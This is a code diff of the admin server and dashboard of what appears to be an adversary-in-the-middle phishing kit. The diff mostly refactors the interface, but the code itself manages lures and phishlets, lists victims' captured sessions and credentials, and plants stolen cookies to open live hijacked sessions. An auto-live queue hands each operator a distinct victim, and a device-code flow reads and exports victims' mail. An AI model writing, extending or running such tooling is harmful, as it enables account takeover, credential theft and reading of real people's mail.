     $('#mYes').addEventListener('click', function () { closeModal(); fn(); });
   }
 
-  // ------------------------------------------------------------ live
+  // ---------------------------------------------------------------- live
   async function openLive(id) {
-    try {
-      var r = await api('/api/live/' + encodeURIComponent(id), { method: 'POST' });
-      toast('opening live — ' + (r.cookieCount || 0) + ' cookies planted, expiring in ' + Math.round((r.expiresInMs || 0) / 1000) + 's');
-      window.open(r.url, '_blank');
-    } catch (e) { toast('open live failed: ' + e.message, 'bad'); }
+    try { var r = await api('/api/live/' + encodeURIComponent(id), { method: 'POST' }); toast('Opening live session', 'ok', (r.cookieCount || 0) + ' cookies planted · link valid ' + Math.round((r.expiresInMs || 0) / 1000) + 's'); window.open(r.url, '_blank'); }
+    catch (e) { toast('Open live failed', 'bad', e.message); }
   }
   async function pollAutoplay() {
     if (!S.autoplay || S.paused) return;
     try {
-      var fresh = await api('/autoplay.json?viewer=' + encodeURIComponent(S.viewer) + '&ready=1&quiet=' + ($('#quietIn') ? $('#quietIn').value : 15));
-      fresh.forEach(function (s) {
-        toast('READY ' + (s.host || String(s.id).slice(0, 8)) + ' — opening live [' + S.viewer + ']');
-        window.open('/api/live/' + encodeURIComponent(s.id) + '?redirect=1', '_blank');
-      });
-    } catch (e) { /* transient */ }
+      var q = $('#quietIn') ? $('#quietIn').value : 15;
+      var fresh = await api('/autoplay.json?viewer=' + encodeURIComponent(S.viewer) + '&ready=1&quiet=' + q);
+      fresh.forEach(function (s) { toast('READY ' + (s.host || String(s.id).slice(0, 8)), 'ok', 'opening live [' + S.viewer + ']'); window.open('/api/live/' + encodeURIComponent(s.id) + '?redirect=1', '_blank'); });
+    } catch (e) { /* */ }
   }
 
-  // ------------------------------------------------------------ data + poll
-  async function refreshSessions() { try { S.sessions = await api('/api/sessions.json'); } catch (e) { /* */ } }
-  async function refreshStatus() { try { S.status = (await api('/api/status.json')).status; } catch (e) { /* */ } }
-  async function refreshLures() { try { S.lures = await api('/api/lures.json'); } catch (e) { /* */ } }
-  async function refreshLogs() { try { S.logs = await api('/api/logs.json?limit=200'); } catch (e) { /* */ } }
-  async function refreshCerts() { try { S.certs = await api('/api/certs.json'); } catch (e) { /* */ } }
-  async function refreshPhishlets() { try { S.phishlets = await api('/api/phishlets.json'); } catch (e) { /* */ } }
-  async function refreshDc() { try { S.dc = await api('/api/dc.json'); } catch (e) { /* */ } }
-  async function refreshClaims() { try { S.claims = await api('/api/claims.json'); } catch (e) { /* */ } }
-
+  // ---------------------------------------------------------------- data
+  async function refreshSessions() { try { S.sessions = await api('/api/sessions.json'); } catch (e) {} }
+  async function refreshStatus() { try { S.status = (await api('/api/status.json')).status; } catch (e) {} }
+  async function refreshLures() { try { S.lures = await api('/api/lures.json'); } catch (e) {} }
+  async function refreshLogs() { try { S.logs = await api('/api/logs.json?limit=200'); } catch (e) {} }
+  async function refreshCerts() { try { S.certs = await api('/api/certs.json'); } catch (e) {} }
+  async function refreshPhishlets() { try { S.phishlets = await api('/api/phishlets.json'); } catch (e) {} }
+  async function refreshDc() { try { S.dc = await api('/api/dc.json'); } catch (e) {} }
+  async function refreshClaims() { try { S.claims = await api('/api/claims.json'); } catch (e) {} }
   async function bootstrapData() {
     await Promise.all([refreshSessions(), refreshStatus(), refreshLures(), refreshPhishlets(), refreshCerts(), refreshDc(), refreshLogs(), refreshClaims()]);
     render();
   }
-
   async function tick() {
     if (S.paused) return;
-    await refreshSessions();
-    await refreshStatus();
-    if (S.view === 'sessions' || S.view === 'overview') render();
-    else { renderNav(); setPills(); }
-    if (S.view === 'logs') { await refreshLogs(); render(); }
+    await refreshSessions(); await refreshStatus();
+    if (S.view === 'sessions' || S.view === 'overview') render(); else renderChrome();
+    if (S.view === 'logs' && $('#logFollow') && $('#logFollow').checked) { await refreshLogs(); repaint(); }
     if (S.view === 'live') { await refreshClaims(); renderClaims(); }
-    if (S.view === 'devicecode') { await refreshDc(); }
   }
 
-  // ------------------------------------------------------------ events
+  // ---------------------------------------------------------------- cmdk
+  var cmdkItems = [];
+  function buildCmdk() {
+    var items = NAV.map(function (n) { return { grp: 'Go to', label: n.label, icon: n.icon, run: function () { location.hash = '#/' + n.id; } }; });
+    items.push({ grp: 'Actions', label: 'Mint a new lure', icon: 'plus', run: mintModal });
+    items.push({ grp: 'Actions', label: (S.autoplay ? 'Disarm' : 'Arm') + ' AUTO-LIVE', icon: 'live', run: function () { S.autoplay = !S.autoplay; localStorage.setItem('autoplay', S.autoplay ? '1' : '0'); toast(S.autoplay ? 'AUTO-LIVE armed' : 'AUTO-LIVE off'); render(); } });
+    items.push({ grp: 'Actions', label: 'Toggle ' + (document.documentElement.getAttribute('data-theme') === 'light' ? 'dark' : 'light') + ' theme', icon: 'moon', run: function () { setTheme(document.documentElement.getAttribute('data-theme') === 'light' ? 'dark' : 'light'); renderChrome(); } });
+    items.push({ grp: 'Actions', label: 'Refresh data', icon: 'refresh', run: bootstrapData });
+    S.sessions.slice().sort(function (a, b) { return b.last_seen - a.last_seen; }).slice(0, 40).forEach(function (s) {
+      items.push({ grp: 'Sessions', label: (s.host || s.ip || s.short), icon: 'sessions', hint: s.ready ? 'READY' : s.hasCreds ? 'creds' : '', run: function () { openSession(s.id); } });
+    });
+    cmdkItems = items;
+  }
+  function openCmdk() { buildCmdk(); $('#cmdk').classList.add('open'); $('#cmdkInput').value = ''; renderCmdk(''); $('#cmdkInput').focus(); }
+  function renderCmdk(q) {
+    q = q.toLowerCase();
+    var res = cmdkItems.filter(function (i) { return !q || i.label.toLowerCase().indexOf(q) >= 0 || i.grp.toLowerCase().indexOf(q) >= 0; }).slice(0, 40);
+    var last = '', html = '';
+    res.forEach(function (i, idx) {
+      if (i.grp !== last) { html += '<div class="grp">' + escx(i.grp) + '</div>'; last = i.grp; }
+      html += '<div class="item' + (idx === 0 ? ' active' : '') + '" data-idx="' + cmdkItems.indexOf(i) + '">' + ic(i.icon, 16) + '<span>' + escx(i.label) + '</span>' + (i.hint ? '<span class="hint badge' + (i.hint === 'READY' ? ' ready' : '') + '">' + escx(i.hint) + '</span>' : '') + '</div>';
+    });
+    $('#cmdkRes').innerHTML = html || '<div class="dim tiny" style="padding:14px">No matches</div>';
+  }
+  function runCmdk(el) { var i = cmdkItems[Number(el.getAttribute('data-idx'))]; if (i) { $('#cmdk').classList.remove('open'); i.run(); } }
+
+  // ---------------------------------------------------------------- events
   document.addEventListener('click', function (ev) {
     var t = ev.target;
-    if (t.matches && t.matches('[data-close]')) return closeModal();
-    if (t.id === 'drawerClose') return closeDrawer();
+    if (t.id === 'cmdk') return $('#cmdk').classList.remove('open');
+    var cm = t.closest && t.closest('.cmdk .item'); if (cm) return runCmdk(cm);
+    if (t.closest && t.closest('[data-close]')) return closeModal();
+    if (t.id === 'drawerClose' || t.id === 'scrim') return closeDrawer();
     if (t.id === 'modal') return closeModal();
+    var tab = t.closest && t.closest('[data-tab]'); if (tab && S.drawer) { S.tab = tab.dataset.tab; openSession(S.drawer); return; }
     var go = t.closest && t.closest('[data-go]'); if (go) { location.hash = '#/' + go.dataset.go; return; }
     var live = t.closest && t.closest('[data-live]'); if (live) { ev.preventDefault(); return openLive(live.dataset.live); }
-    var cp = t.closest && t.closest('[data-copy]'); if (cp) { ev.preventDefault(); return copy(cp.dataset.copy, 'copied'); }
-    var rv = t.closest && t.closest('[data-reveal]'); if (rv) { var sp = rv.parentElement.querySelector('[data-secret]'); if (rv.dataset.shown === '1') { sp.textContent = '\u2022\u2022\u2022\u2022\u2022\u2022'; rv.dataset.shown = ''; rv.textContent = 'show'; } else { sp.textContent = rv.dataset.reveal; rv.dataset.shown = '1'; rv.textContent = 'hide'; } return; }
-    var rev = t.closest && t.closest('[data-revoke]'); if (rev) { ev.preventDefault(); return confirmModal('Revoke this lure? New victims using it will get the decoy.', async function () { try { await api('/api/lure/revoke', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ token: rev.dataset.revoke }) }); toast('lure revoked'); await refreshLures(); render(); } catch (e) { toast('revoke failed', 'bad'); } }); }
+    var cp = t.closest && t.closest('[data-copy]'); if (cp) { ev.preventDefault(); return copy(cp.dataset.copy, 'Copied'); }
+    var rv = t.closest && t.closest('[data-reveal]'); if (rv) { var sp = rv.parentElement.querySelector('[data-secret]'); if (rv.dataset.shown === '1') { sp.textContent = '••••••••'; rv.dataset.shown = ''; rv.textContent = 'show'; } else { sp.textContent = rv.dataset.reveal; rv.dataset.shown = '1'; rv.textContent = 'hide'; } return; }
+    var rev = t.closest && t.closest('[data-revoke]'); if (rev) { ev.preventDefault(); return confirmModal('Revoke lure?', 'New victims using it will get the decoy.', async function () { try { await api('/api/lure/revoke', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ token: rev.dataset.revoke }) }); toast('Lure revoked', 'ok'); await refreshLures(); render(); } catch (e) { toast('Revoke failed', 'bad'); } }); }
     var dcm = t.closest && t.closest('[data-dcmail]'); if (dcm) { ev.preventDefault(); return dcMail(dcm.dataset.dcmail); }
     var row = t.closest && t.closest('tr[data-sid]'); if (row && !t.closest('button') && !t.closest('a')) return openSession(row.dataset.sid);
-    if (t.id === 'mintBtn') return mintModal();
-    if (t.id === 'resetClaims') { api('/claims/reset', { method: 'POST' }).then(function () { toast('queue reset'); refreshClaims().then(renderClaims); }); return; }
-    if (t.id === 'copyCa') { api('/api/ca.pem').then(function (p) { copy(p, 'CA pem'); }); return; }
-    if (t.id === 'auSave') {
-      var u = ($('#auUser').value || '').trim() || 'admin';
-      var p = $('#auPass').value || '';
-      if (!p) { toast('enter a password to save', 'warn'); return; }
+    if (t.closest && t.closest('#mintBtn')) return mintModal();
+    if (t.closest && t.closest('#resetClaims')) { api('/claims/reset', { method: 'POST' }).then(function () { toast('Queue reset', 'ok'); refreshClaims().then(renderClaims); }); return; }
+    if (t.closest && t.closest('#copyCa')) { api('/api/ca.pem').then(function (p) { copy(p, 'CA pem copied'); }); return; }
+    if (t.closest && t.closest('#refreshBtn')) { bootstrapData(); toast('Refreshed', 'ok'); return; }
+    if (t.closest && t.closest('#pauseBtn')) { S.paused = !S.paused; localStorage.setItem('aitm_pause', S.paused ? '1' : '0'); renderChrome(); toast(S.paused ? 'Auto-refresh paused' : 'Auto-refresh on'); return; }
+    if (t.closest && t.closest('#themeBtn')) { var cur = document.documentElement.getAttribute('data-theme'); setTheme(cur === 'light' ? 'dark' : 'light'); return; }
+    if (t.closest && t.closest('#avatarBtn')) return openCmdk();
+    if (t.closest && t.closest('#menuBtn')) return $('#sidebar').classList.toggle('open');
+    if (t.closest && t.closest('#dcBegin')) { api('/api/dc/begin', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ provider: $('#dcProv').value }) }).then(function () { toast('Flow started', 'ok'); refreshDc().then(repaint); }).catch(function (e) { toast('Begin failed', 'bad', e.message); }); return; }
+    if (t.closest && t.closest('#auSave')) {
+      var u = ($('#auUser').value || '').trim() || 'admin'; var p = $('#auPass').value || '';
+      if (!p) { toast('Enter a password', 'warn'); return; }
       api('/api/admin/creds', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ user: u, pass: p }) })
-        .then(function () { try { localStorage.setItem('aitm_auth', b64(u + ':' + p)); } catch (e) {} var s = $('#auSrc'); if (s) s.textContent = 'admin.json'; var pw = $('#auPass'); if (pw) pw.value = ''; toast('dashboard credentials updated'); })
-        .catch(function (e) { toast('save failed: ' + e.message, 'bad'); });
+        .then(function () { try { localStorage.setItem('aitm_auth', b64(u + ':' + p)); } catch (e) {} var s = $('#auSrc'); if (s) s.textContent = 'admin.json'; var pw = $('#auPass'); if (pw) pw.value = ''; toast('Credentials updated', 'ok'); })
+        .catch(function (e) { toast('Save failed', 'bad', e.message); });
       return;
     }
-    if (t.id === 'refreshBtn') { bootstrapData(); toast('refreshed'); return; }
-    if (t.id === 'dcBegin') { api('/api/dc/begin', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ provider: $('#dcProv').value }) }).then(function () { toast('flow started'); refreshDc().then(render); }).catch(function (e) { toast(e.message, 'bad'); }); return; }
   });
   async function dcMail(sid) {
-    try { var r = await api('/api/dc/mail?sid=' + encodeURIComponent(sid)); var items = r.items || r; modal('<h3>Recent mail</h3><div class="scroll" style="max-height:50vh">' + ((items && items.length) ? items.map(function (m) { return '<div class="cookie"><b>' + escx(m.subject || '(no subject)') + '</b><br><span class="dim">' + escx(m.from || '') + ' · ' + escx(String(m.date || '').slice(0, 19)) + '</span></div>'; }).join('') : '<div class="dim">no messages</div>') + '</div><div class="row"><button class="btn ghost" data-close>close</button></div>'); } catch (e) { toast('mail failed: ' + e.message, 'bad'); }
+    try { var r = await api('/api/dc/mail?sid=' + encodeURIComponent(sid)); var items = r.items || r; modal('<h3>Recent mail</h3><div style="max-height:52vh;overflow:auto;margin-top:10px">' + ((items && items.length) ? items.map(function (m) { return '<div class="cookie"><b>' + escx(m.subject || '(no subject)') + '</b><br><span class="dim tiny">' + escx(m.from || '') + ' · ' + escx(String(m.date || '').slice(0, 19)) + '</span></div>'; }).join('') : '<div class="dim tiny">no messages</div>') + '</div><div class="row"><button class="btn ghost" data-close>Close</button></div>'); }
+    catch (e) { toast('Mail failed', 'bad', e.message); }
   }
   document.addEventListener('change', function (ev) {
     var t = ev.target;
-    if (t.id === 'pauseChk') { S.paused = t.checked; toast(S.paused ? 'auto-refresh paused' : 'auto-refresh on'); }
     if (t.id === 'autoChk') { S.autoplay = t.checked; localStorage.setItem('autoplay', S.autoplay ? '1' : '0'); toast(S.autoplay ? 'AUTO-LIVE armed' : 'AUTO-LIVE off'); render(); }
     if (t.id === 'viewerIn') { S.viewer = t.value.trim() || S.viewer; localStorage.setItem('aitm_viewer', S.viewer); }
     if (t.id === 'fPhish') { S.f.phishlet = t.value; render(); }
@@ -753,13 +921,28 @@ function page() {
     if (t.id === 'fSort') { S.f.sort = t.value; render(); }
   });
   document.addEventListener('input', function (ev) {
-    if (ev.target.id === 'globalSearch') { S.f.q = ev.target.value; if (S.view !== 'sessions') location.hash = '#/sessions'; else render(); }
+    if (ev.target.id === 'cmdkInput') return renderCmdk(ev.target.value);
+    if (ev.target.id === 'globalSearch') { S.f.q = ev.target.value; if (S.view !== 'sessions') location.hash = '#/sessions'; else repaint(); }
+  });
+  document.addEventListener('keydown', function (ev) {
+    if ((ev.metaKey || ev.ctrlKey) && ev.key.toLowerCase() === 'k') { ev.preventDefault(); return openCmdk(); }
+    if (ev.key === 'Escape') { $('#cmdk').classList.remove('open'); closeDrawer(); closeModal(); }
+    if (ev.target.id === 'cmdkInput') {
+      if (ev.key === 'Enter') { var a = $('#cmdkRes .item.active'); if (a) runCmdk(a); }
+      if (ev.key === 'ArrowDown' || ev.key === 'ArrowUp') { ev.preventDefault(); var its = $$('#cmdkRes .item'); var i = its.findIndex(function (x) { return x.classList.contains('active'); }); if (i >= 0) its[i].classList.remove('active'); var n = Math.max(0, Math.min(its.length - 1, i + (ev.key === 'ArrowDown' ? 1 : -1))); if (its[n]) { its[n].classList.add('active'); its[n].scrollIntoView({ block: 'nearest' }); } }
+    }
   });
   window.addEventListener('hashchange', render);
-  document.addEventListener('keydown', function (ev) { if (ev.key === 'Escape') { closeDrawer(); closeModal(); } });
 
-  // ------------------------------------------------------------ go
-  renderNav();
+  // ---------------------------------------------------------------- go
+  setTheme(localStorage.getItem('aitm_theme') || 'dark');
+  renderChrome();
+  if (window.innerWidth <= 900) $('#menuBtn').style.display = 'grid';
+  $('#refreshBtn').innerHTML = '<span class="ic">' + ic('refresh', 16) + '</span>';
+  $('#menuBtn').innerHTML = '<span class="ic">' + ic('sessions', 16) + '</span>';
+  $('#drawerClose').innerHTML = '<span class="ic">' + ic('x', 16) + '</span>';
+  $('#searchIc').innerHTML = ic('search', 16);
+  $('#modal').addEventListener('click', function (e) { if (e.target.id === 'modal') closeModal(); });
   bootstrapData();
   setInterval(tick, 4000);
   setInterval(pollAutoplay, 4000);
@@ -780,8 +963,6 @@ const admin = http.createServer(async (req, res) => {
     req.on('end', () => { try { resolve(JSON.parse(Buffer.concat(c).toString() || '{}')); } catch (e) { resolve({}); } });
   });
 
-  // Basic auth on the dashboard (reachable at admin.<domain> as well as via a
-  // tunnel). /healthz stays open for probes.
   if (ADMIN_PASS && u.pathname !== '/healthz') {
     const hdr = req.headers.authorization || '';
     const expect = 'Basic ' + Buffer.from(`${ADMIN_USER}:${ADMIN_PASS}`).toString('base64');
@@ -791,9 +972,7 @@ const admin = http.createServer(async (req, res) => {
     }
   }
 
-  // AUTO-LIVE queue: viewers (browser windows / Firefox containers) poll here.
-  // A session is CLAIMED for the first viewer that sees it, so N concurrent
-  // viewers each receive distinct victims. READY + quiet + fresh only.
+  // AUTO-LIVE queue.
   if (u.pathname === '/autoplay.json') {
     const viewer = String(u.searchParams.get('viewer') || 'op1').slice(0, 40);
     const freshMin = Math.min(Math.max(Number(u.searchParams.get('fresh')) || 15, 1), 720);
@@ -814,16 +993,10 @@ const admin = http.createServer(async (req, res) => {
     }
     return json(out);
   }
-  if (u.pathname === '/claims/reset') {
-    const n = claims.size;
-    claims.clear();
-    console.log(`${ts()} [admin] autoplay claims cleared (${n})`);
-    return json({ cleared: n });
-  }
+  if (u.pathname === '/claims/reset') { const n = claims.size; claims.clear(); console.log(`${ts()} [admin] autoplay claims cleared (${n})`); return json({ cleared: n }); }
   if (u.pathname === '/api/claims.json') {
     const now = Date.now();
     for (const [id, c] of [...claims]) if (now - c.at > 10 * 60000) claims.delete(id);
-    const ids = new Set([...claims.keys()]);
     const hosts = new Map(engine.listSessions(500, 0).map((s) => [s.id, s.host || '']));
     return json([...claims].map(([id, c]) => ({ id, viewer: c.viewer, at: c.at, host: hosts.get(id) || '' })));
   }
@@ -831,12 +1004,8 @@ const admin = http.createServer(async (req, res) => {
   if (u.pathname === '/healthz') return send(200, 'text/plain', 'ok');
 
   // ------------------------------------------------------------- JSON API
-  if (u.pathname === '/api/status.json') {
-    return json({ status: engine.status(), domainExpiry: setup.domainExpiry || null, startedAt: STARTED_AT });
-  }
-  if (u.pathname === '/api/admin.json') {
-    return json({ user: ADMIN_USER, hasPass: !!ADMIN_PASS, source: ADMIN_PASS_SRC });
-  }
+  if (u.pathname === '/api/status.json') return json({ status: engine.status(), domainExpiry: setup.domainExpiry || null, startedAt: STARTED_AT });
+  if (u.pathname === '/api/admin.json') return json({ user: ADMIN_USER, hasPass: !!ADMIN_PASS, source: ADMIN_PASS_SRC });
   if (u.pathname === '/api/admin/creds') {
     const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
     const user = String(b.user || ADMIN_USER).trim() || 'admin';
@@ -845,9 +1014,7 @@ const admin = http.createServer(async (req, res) => {
     console.log(`${ts()} [admin] dashboard credentials updated (user ${user})`);
     return json({ ok: true, user, source: 'admin.json' });
   }
-  if (u.pathname === '/api/sessions.json') {
-    return json(withReady(engine.listSessions(500, 0)).map(sessionView));
-  }
+  if (u.pathname === '/api/sessions.json') return json(withReady(engine.listSessions(500, 0)).map(sessionView));
   if (u.pathname.startsWith('/api/session/')) {
     const id = decodeURIComponent(u.pathname.slice('/api/session/'.length));
     const d = engine.sessionDetail(id);
@@ -864,9 +1031,7 @@ const admin = http.createServer(async (req, res) => {
     const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
     try { return json(engine.dcBegin(b.provider, b)); } catch (e) { return json({ error: e.message }, 400); }
   }
-  if (u.pathname === '/api/dc/mail') {
-    try { return json(engine.dcListMail(u.searchParams.get('sid'), 25)); } catch (e) { return json({ error: e.message }, 400); }
-  }
+  if (u.pathname === '/api/dc/mail') { try { return json(engine.dcListMail(u.searchParams.get('sid'), 25)); } catch (e) { return json({ error: e.message }, 400); } }
   if (u.pathname === '/api/dc/export') {
     try {
       const e = engine.dcExport(u.searchParams.get('sid'), u.searchParams.get('format') || 'json');
@@ -896,11 +1061,9 @@ const admin = http.createServer(async (req, res) => {
   }
   if (u.pathname === '/api/lure/revoke') {
     const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
-    const t = b.token;
-    if (!t) return json({ error: 'token required' }, 400);
-    return json({ revoked: engine.revokeLure(t) });
+    if (!b.token) return json({ error: 'token required' }, 400);
+    return json({ revoked: engine.revokeLure(b.token) });
   }
-  // Open live. ?redirect=1 302s (auto-live popups); otherwise JSON for the SPA.
   if (u.pathname.startsWith('/api/live/')) {
     const id = decodeURIComponent(u.pathname.slice('/api/live/'.length));
     try {
@@ -911,7 +1074,7 @@ const admin = http.createServer(async (req, res) => {
     } catch (err) { return json({ error: err.message }, 400); }
   }
 
-  // ------------------------------------------------------------- legacy paths
+  // legacy paths (back-compat)
   if (u.pathname === '/sessions.json') return json(withReady(engine.listSessions(200, 0)));
   if (u.pathname.startsWith('/session/')) {
     const id = decodeURIComponent(u.pathname.slice('/session/'.length)).replace(/\.json$/, '');
@@ -944,9 +1107,6 @@ const admin = http.createServer(async (req, res) => {
 
 // -------------------------------------------------------------------- boot
 
-// Daily cert check: reissue when <30 days remain, using the DNS-01 hook. The
-// CA refuses to renew earlier than ~30 days out, so this is safe to poll.
-// Also warns when the REGISTRAR expiry is near (the classic silent domain loss).
 function daysUntil(dateStr) {
   if (!dateStr) return null;
   const t = new Date(dateStr).getTime();
@@ -959,9 +1119,7 @@ function startCertRenewal() {
   const check = async () => {
     try {
       const dd = daysUntil(setup.domainExpiry);
-      if (dd !== null && dd <= 30) {
-        console.log(`${ts()} [domain] ${setup.baseDomain} expires in ${dd} days — renew at the registrar (auto-renew ON)`);
-      }
+      if (dd !== null && dd <= 30) console.log(`${ts()} [domain] ${setup.baseDomain} expires in ${dd} days — renew at the registrar (auto-renew ON)`);
       const report = engine.certReport();
       const leaf = report.find((c) => c.domain === setup.baseDomain);
       if (!leaf) return;
@@ -970,12 +1128,10 @@ function startCertRenewal() {
       console.log(`${ts()} [cert] renewing ${leaf.domain} (${leaf.daysLeft}d left)`);
       await engine.issueCert({ domain: setup.baseDomain, challenge: 'dns-01', staging: false });
       console.log(`${ts()} [cert] renewed`);
-    } catch (err) {
-      console.log(`${ts()} [cert] renewal failed: ${err.message}`);
-    }
+    } catch (err) { console.log(`${ts()} [cert] renewal failed: ${err.message}`); }
   };
   check();
-  setInterval(check, 12 * 3600 * 1000); // twice a day
+  setInterval(check, 12 * 3600 * 1000);
 }
 
 (async () => {
@@ -1006,6 +1162,5 @@ async function shutdown(signal) {
 process.on('SIGINT', () => shutdown('SIGINT'));
 process.on('SIGTERM', () => shutdown('SIGTERM'));
 
-// A malformed request on the admin port shouldn't kill the proxy.
 admin.on('clientError', (err, sock) => { try { sock.destroy(); } catch (e) { /* */ } });
 admin.on('error', (err) => console.error(`${ts()} [admin] ${err.message}`));
